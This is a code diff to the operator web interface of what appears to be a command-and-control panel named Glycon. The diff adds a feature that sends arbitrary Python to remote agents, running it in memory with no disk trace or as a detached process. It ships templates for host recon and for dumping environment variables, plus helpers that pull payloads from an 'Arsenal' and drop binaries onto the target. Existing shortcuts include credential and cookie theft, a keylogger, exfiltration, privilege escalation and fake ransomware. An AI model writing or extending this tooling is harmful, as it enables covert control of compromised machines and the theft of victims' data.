@@ -65,6 +65,7 @@
         <div class="px-4 py-1.5 bg-slate-900/80 border-b border-slate-800/80 flex flex-wrap items-center gap-1.5">
             <span class="text-[11px] font-mono uppercase text-slate-500 mr-1">Quick:</span>
             <button type="button" class="term-shortcut-btn px-2 py-0.5 rounded bg-slate-800/90 hover:bg-slate-700 text-emerald-400 border border-slate-700/80 text-xs font-mono transition-colors" data-cmd="#help">#help</button>
+            <button type="button" class="term-shortcut-btn px-2 py-0.5 rounded bg-slate-800/90 hover:bg-slate-700 text-emerald-300 border border-emerald-500/30 text-xs font-mono transition-colors" data-cmd="#python" title="Execute Python script (.py file or custom code)">#python</button>
             <button type="button" class="term-shortcut-btn px-2 py-0.5 rounded bg-slate-800/90 hover:bg-slate-700 text-slate-200 border border-slate-700/80 text-xs font-mono transition-colors" data-cmd="#ps">#ps</button>
             <button type="button" class="term-shortcut-btn px-2 py-0.5 rounded bg-slate-800/90 hover:bg-slate-700 text-slate-200 border border-slate-700/80 text-xs font-mono transition-colors" data-cmd="#who">#who</button>
             <button type="button" class="term-shortcut-btn px-2 py-0.5 rounded bg-slate-800/90 hover:bg-slate-700 text-cyan-400 border border-slate-700/80 text-xs font-mono transition-colors" data-cmd="#upload">#upload</button>
@@ -75,7 +76,7 @@
         </div>
 
         <!-- Terminal Output Viewport -->
-        <div id="terminal" class="h-[540px] bg-[#070a10] text-slate-100 p-4 overflow-y-auto font-mono text-xs leading-relaxed whitespace-pre-wrap select-text"></div>
+        <div id="terminal" class="h-[540px] bg-slate-950/90 text-slate-100 p-4 overflow-y-auto font-mono text-xs leading-relaxed whitespace-pre-wrap select-text"></div>
 
         <!-- Command Prompt Bar -->
         <div class="p-3 bg-slate-950 border-t border-slate-800 flex flex-col sm:flex-row items-stretch sm:items-center gap-2">
@@ -179,6 +180,78 @@
         </div>
     </div>
 </div>
+
+<!-- Python Script Runner Modal -->
+<div class="glycon-modal modal fixed inset-0 z-50 hidden items-center justify-center p-4 bg-slate-950/80 backdrop-blur-sm" id="pythonScriptModal" tabindex="-1">
+    <div class="bg-slate-900 border border-slate-800 rounded-2xl shadow-2xl max-w-2xl w-full overflow-hidden">
+        <div class="px-6 py-4 border-b border-slate-800 flex items-center justify-between bg-slate-950/50">
+            <div class="flex items-center gap-2.5">
+                <span class="text-emerald-400">{{ icon('terminal', 'w-5 h-5') }}</span>
+                <div>
+                    <h3 class="text-base font-semibold text-slate-100">Execute Python Script on {{ agent.hostname }}</h3>
+                    <p class="text-xs text-slate-400">Upload a .py file, load from Arsenal, or write custom Python code</p>
+                </div>
+            </div>
+            <button type="button" data-modal-close class="text-slate-400 hover:text-slate-100 p-1.5 rounded-lg hover:bg-slate-800">
+                {{ icon('close', 'w-5 h-5') }}
+            </button>
+        </div>
+        <div class="p-6 space-y-4 max-h-[78vh] overflow-y-auto">
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+                <div>
+                    <label for="pythonScriptFile" class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1.5">Load Local .py File</label>
+                    <input type="file" id="pythonScriptFile" accept=".py,.txt" class="tactical-input text-xs file:mr-3 file:py-1 file:px-2.5 file:rounded-lg file:border-0 file:text-xs file:font-semibold file:bg-emerald-500/15 file:text-emerald-400">
+                </div>
+                <div>
+                    <label for="pythonArsenalSelect" class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1.5">Or Load from Arsenal</label>
+                    <select id="pythonArsenalSelect" class="tactical-select w-full font-mono text-xs">
+                        <option value="">Select .py script from Arsenal...</option>
+                    </select>
+                </div>
+            </div>
+
+            <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+                <div>
+                    <label for="pythonExecMode" class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1.5">Execution Mode</label>
+                    <select id="pythonExecMode" class="tactical-select w-full text-xs">
+                        <option value="memory">In-Memory (exec — Zero Disk, Captures stdout/result)</option>
+                        <option value="subprocess">Isolated Subprocess (sys.executable -c, Captures stdout/stderr)</option>
+                        <option value="background">Detached Background Process (Non-blocking, Returns PID)</option>
+                    </select>
+                </div>
+                <div>
+                    <label for="pythonScriptArgs" class="block text-xs font-semibold uppercase tracking-wider text-slate-400 mb-1.5">Script Arguments (sys.argv[1:])</label>
+                    <input type="text" id="pythonScriptArgs" class="tactical-input font-mono text-xs" placeholder="Optional: --target 10.0.0.1 --verbose">
+                </div>
+            </div>
+
+            <div>
+                <div class="flex flex-wrap items-center justify-between gap-2 mb-1.5">
+                    <label for="pythonScriptCode" class="block text-xs font-semibold uppercase tracking-wider text-slate-400">Python Script Code</label>
+                    <div class="flex flex-wrap items-center gap-1.5">
+                        <span class="text-[11px] font-mono text-slate-500">Templates:</span>
+                        <button type="button" class="py-snippet-btn px-2 py-0.5 rounded bg-slate-800 hover:bg-slate-700 text-emerald-400 border border-slate-700 text-[11px] font-mono" data-snippet="recon">SysRecon</button>
+                        <button type="button" class="py-snippet-btn px-2 py-0.5 rounded bg-slate-800 hover:bg-slate-700 text-cyan-400 border border-slate-700 text-[11px] font-mono" data-snippet="net">NetInterfaces</button>
+                        <button type="button" class="py-snippet-btn px-2 py-0.5 rounded bg-slate-800 hover:bg-slate-700 text-[11px] font-mono text-slate-300 border border-slate-700" data-snippet="env">EnvDump</button>
+                        <button type="button" class="py-snippet-btn px-2 py-0.5 rounded bg-slate-800 hover:bg-slate-700 text-amber-400 border border-slate-700 text-[11px] font-mono" data-snippet="arsenal">ArsenalFetch</button>
+                    </div>
+                </div>
+                <textarea id="pythonScriptCode" rows="11" spellcheck="false" class="tactical-input font-mono text-xs leading-relaxed" placeholder="# Write or load Python script here...&#10;# All print() output (stdout/stderr) and optional 'result' variable are captured and returned to terminal.&#10;import os, platform, socket&#10;print(f'Host: {socket.gethostname()} | OS: {platform.platform()} | PID: {os.getpid()}')"></textarea>
+                <div class="flex items-center justify-between text-[11px] text-slate-500 mt-1 font-mono">
+                    <span id="pythonScriptNameLabel">Script: inline_script.py</span>
+                    <span>Tip: Or run inline via #python &lt;code&gt;</span>
+                </div>
+            </div>
+        </div>
+        <div class="px-6 py-3.5 bg-slate-950/60 border-t border-slate-800 flex items-center justify-end gap-2.5">
+            <button type="button" data-modal-close class="tactical-btn-secondary">Cancel</button>
+            <button type="button" id="sendPythonScriptBtn" class="tactical-btn-primary">
+                {{ icon('send', 'w-4 h-4') }}
+                <span>Execute on Agent</span>
+            </button>
+        </div>
+    </div>
+</div>
 {% endblock %}
 
 {% block extra_js %}
@@ -189,7 +262,7 @@ document.addEventListener('DOMContentLoaded', function() {
     const INITIAL_WS_CONNECTED = {{ 'true' if agent.ws_connected else 'false' }};
 
     const BUILTIN_SHORTCUTS = [
-        '#help', '#ps', '#who', '#upload', '#exfiltrate ', '#screenshot',
+        '#help', '#python', '#ps', '#who', '#upload', '#exfiltrate ', '#screenshot',
         '#webshot', '#captureaudio ', '#creds', '#cookies', '#keylogger',
         '#nokeylogger', '#getsystem', '#spawnas ', '#uacloop',
         '#socks start', '#socks stop', '#socks status', '#fakeransom', '#clearransom'
@@ -232,38 +305,23 @@ document.addEventListener('DOMContentLoaded', function() {
 
     function renderText(text, container) {
         if (!text) return;
-        const cleaned = cleanText(text);
-        const hasAnsi = /[\x1B\u001b]\[[0-9;]*m/.test(cleaned);
-        if (!hasAnsi) {
-            container.textContent = cleaned;
-            return;
+        let displayStr = String(text);
+        const trimmed = displayStr.trim();
+        if (trimmed.startsWith('{') && trimmed.endsWith('}')) {
+            try {
+                const parsed = JSON.parse(trimmed);
+                if (parsed && typeof parsed === 'object' && !Array.isArray(parsed)) {
+                    if (typeof parsed.output === 'string') {
+                        displayStr = parsed.output;
+                    } else if (typeof parsed.stdout === 'string') {
+                        displayStr = parsed.stdout + (parsed.stderr ? '\n' + parsed.stderr : '');
+                    } else if (typeof parsed.error === 'string') {
+                        displayStr = `[!] Error: ${parsed.error}` + (parsed.hint ? `\n    Hint: ${parsed.hint}` : '');
+                    }
+                }
+            } catch (_) {}
         }
-
-        const parts = cleaned.split(/[\x1B\u001b]\[/);
-        let result = GlyconUI.escapeHtml(parts[0]);
-
-        for (let i = 1; i < parts.length; i++) {
-            const part = parts[i];
-            const match = part.match(/^([0-9;]*)m([\s\S]*)/);
-            if (match) {
-                const codes = match[1].split(';');
-                const content = GlyconUI.escapeHtml(match[2]);
-                let styles = [];
-                codes.forEach(code => {
-                    if (code === '0' || code === '') styles = [];
-                    else if (code === '31') styles.push('color: #fb7185; font-weight: bold;');
-                    else if (code === '32') styles.push('color: #34d399;');
-                    else if (code === '33') styles.push('color: #fbbf24;');
-                    else if (code === '34') styles.push('color: #38bdf8;');
-                    else if (code === '36') styles.push('color: #22d3ee;');
-                    else if (code === '1') styles.push('font-weight: bold;');
-                });
-                result += styles.length > 0 ? `<span style="${styles.join(' ')}">${content}</span>` : content;
-            } else {
-                result += GlyconUI.escapeHtml(part);
-            }
-        }
-        container.innerHTML = result;
+        container.innerHTML = GlyconUI.ansiToHtml(cleanText(displayStr));
     }
 
     function normalizePath(path) {
@@ -492,6 +550,13 @@ document.addEventListener('DOMContentLoaded', function() {
             return;
         }
 
+        if (command.toLowerCase() === '#python' || command.toLowerCase() === '#py') {
+            loadPythonArsenalList();
+            GlyconUI.openModal('pythonScriptModal');
+            commandInput.value = '';
+            return;
+        }
+
         if (command.toLowerCase().startsWith('#upload')) {
             const parts = command.split(' ');
             if (currentDir && currentDir !== '?') {
@@ -579,6 +644,151 @@ document.addEventListener('DOMContentLoaded', function() {
         a.download = `glycon_terminal_${AGENT_ID}_${Date.now()}.log`;
         a.click();
     });
+
+    // Python Script Runner Modal handlers in Terminal
+    let currentPythonScriptName = 'inline_script.py';
+    const PY_SNIPPETS = {
+        recon: `import os, sys, platform, socket, getpass\nprint("=== Host & Runtime Telemetry ===")\nprint(f"Hostname   : {socket.gethostname()}")\nprint(f"User       : {getpass.getuser()}")\nprint(f"OS         : {platform.platform()}")\nprint(f"Python     : {sys.version.split()[0]} ({sys.executable})")\nprint(f"CWD        : {os.getcwd()}")\nprint(f"Agent PID  : {os.getpid()}")`,
+        net: `import socket\nhostname = socket.gethostname()\nprint(f"Hostname: {hostname}")\ntry:\n    _, _, ips = socket.gethostbyname_ex(hostname)\n    for ip in ips:\n        print(f"Interface IP: {ip}")\nexcept Exception as e:\n    print(f"Lookup error: {e}")`,
+        env: `import os\nprint("=== Environment Variables ===")\nfor k in sorted(os.environ.keys()):\n    print(f"{k} = {os.environ[k]}")`,
+        arsenal: `# @arsenal: helper.py, recon.sh, tool.exe\n# Files listed in '# @arsenal:' or passed to arsenal_*() are automatically bundled (or pulled encrypted from C2).\n# Available helpers:\n#   import <module>                      -> Fileless import of <module>.py from Arsenal\n#   arsenal_exec("script.py", args="")   -> Execute another Arsenal Python script in memory\n#   arsenal_shell("recon.sh", args="")   -> Execute Shell/PowerShell/Batch script (.sh, .ps1, .bat) from Arsenal\n#   arsenal_stage("tool.exe")            -> Drop binary/script from Arsenal to temp/dest_dir & return full path\n#   arsenal_read("script.sh")            -> Read text/script file from Arsenal in memory\n#   arsenal_bytes("payload.bin")         -> Read raw bytes from Arsenal in memory\n\nprint("[*] Arsenal runtime helpers ready!")`
+    };
+
+    function loadPythonArsenalList() {
+        const sel = document.getElementById('pythonArsenalSelect');
+        if (!sel) return;
+        fetch('/api/arsenal/list')
+            .then(r => r.json())
+            .then(data => {
+                sel.textContent = '';
+                const defOpt = document.createElement('option');
+                defOpt.value = '';
+                defOpt.textContent = 'Select .py script from Arsenal...';
+                sel.appendChild(defOpt);
+                if (data.status === 'success' && Array.isArray(data.files)) {
+                    data.files
+                        .filter(f => f.toLowerCase().endsWith('.py'))
+                        .forEach(f => {
+                            const opt = document.createElement('option');
+                            opt.value = f;
+                            opt.textContent = f;
+                            sel.appendChild(opt);
+                        });
+                }
+            })
+            .catch(() => {});
+    }
+
+    const pyFileInput = document.getElementById('pythonScriptFile');
+    if (pyFileInput) {
+        pyFileInput.addEventListener('change', function() {
+            if (!this.files || !this.files.length) return;
+            const file = this.files[0];
+            currentPythonScriptName = file.name;
+            const nameLbl = document.getElementById('pythonScriptNameLabel');
+            if (nameLbl) nameLbl.textContent = `Script: ${file.name} (${file.size} bytes)`;
+            const reader = new FileReader();
+            reader.onload = function(evt) {
+                const codeArea = document.getElementById('pythonScriptCode');
+                if (codeArea) codeArea.value = evt.target.result || '';
+            };
+            reader.readAsText(file);
+        });
+    }
+
+    const pyArsenalSelect = document.getElementById('pythonArsenalSelect');
+    if (pyArsenalSelect) {
+        pyArsenalSelect.addEventListener('change', function() {
+            const fname = this.value;
+            if (!fname) return;
+            fetch('/api/arsenal/read/' + encodeURIComponent(fname))
+                .then(r => r.json())
+                .then(data => {
+                    if (data.status === 'success') {
+                        currentPythonScriptName = data.filename;
+                        const codeArea = document.getElementById('pythonScriptCode');
+                        if (codeArea) codeArea.value = data.content || '';
+                        const nameLbl = document.getElementById('pythonScriptNameLabel');
+                        if (nameLbl) nameLbl.textContent = `Script: ${data.filename} (Arsenal)`;
+                    } else {
+                        GlyconUI.toast('Arsenal Error', data.message || 'Could not load script', 'danger');
+                    }
+                })
+                .catch(err => GlyconUI.toast('Arsenal Error', err.message, 'danger'));
+        });
+    }
+
+    document.querySelectorAll('.py-snippet-btn').forEach(btn => {
+        btn.addEventListener('click', function() {
+            const key = this.getAttribute('data-snippet');
+            const codeArea = document.getElementById('pythonScriptCode');
+            if (codeArea && PY_SNIPPETS[key]) {
+                codeArea.value = PY_SNIPPETS[key];
+                currentPythonScriptName = `${key}_snippet.py`;
+                const nameLbl = document.getElementById('pythonScriptNameLabel');
+                if (nameLbl) nameLbl.textContent = `Script: ${currentPythonScriptName}`;
+            }
+        });
+    });
+
+    const pyCodeArea = document.getElementById('pythonScriptCode');
+    if (pyCodeArea) {
+        pyCodeArea.addEventListener('keydown', function(e) {
+            if (e.key === 'Tab') {
+                e.preventDefault();
+                const start = this.selectionStart;
+                const end = this.selectionEnd;
+                this.value = this.value.substring(0, start) + '    ' + this.value.substring(end);
+                this.selectionStart = this.selectionEnd = start + 4;
+            }
+        });
+    }
+
+    const sendPyBtn = document.getElementById('sendPythonScriptBtn');
+    if (sendPyBtn) {
+        sendPyBtn.addEventListener('click', async function() {
+            const code = (document.getElementById('pythonScriptCode')?.value || '').trim();
+            const mode = document.getElementById('pythonExecMode')?.value || 'memory';
+            const args = (document.getElementById('pythonScriptArgs')?.value || '').trim();
+
+            if (!code) {
+                GlyconUI.toast('Missing Script', 'Please provide Python code or upload a .py file', 'warning');
+                return;
+            }
+
+            try {
+                const response = await fetch('/api/task', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                        'Accept': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        agent_id: AGENT_ID,
+                        task_type: 'execute_python',
+                        task_data: {
+                            code: code,
+                            mode: mode,
+                            args: args,
+                            script_name: currentPythonScriptName
+                        }
+                    })
+                });
+                const data = await response.json();
+                if (!response.ok) throw new Error(data.message || 'Failed to queue Python script');
+
+                const infoDiv = document.createElement('div');
+                infoDiv.className = 'text-emerald-400 font-mono mt-1';
+                infoDiv.textContent = `[*] Dispatched Python script '${currentPythonScriptName}' (mode: ${mode}, Task ID: ${data.task_id})`;
+                terminal.appendChild(infoDiv);
+                terminal.scrollTop = terminal.scrollHeight;
+
+                GlyconUI.closeModal('pythonScriptModal');
+            } catch (err) {
+                GlyconUI.toast('Execution Error', err.message, 'danger');
+            }
+        });
+    }
 
     // Upload file handler
     document.getElementById('uploadFileBtn').addEventListener('click', async function() {
